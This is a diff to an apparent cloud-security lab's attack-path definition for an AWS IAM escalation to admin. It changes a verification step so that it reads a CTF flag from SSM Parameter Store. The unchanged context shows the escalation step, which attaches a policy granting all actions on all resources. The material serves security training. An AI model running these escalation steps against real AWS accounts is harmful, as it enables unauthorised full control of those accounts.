@@ -47,7 +47,7 @@ attackMap:
             --policy-name AdminEscalation
             --policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}'
         - description: "Verify administrator access"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-007-to-admin --query 'Parameter.Value' --output text"
     - from: starting-user
       to: ctf-flag
       label: "Read CTF flag"
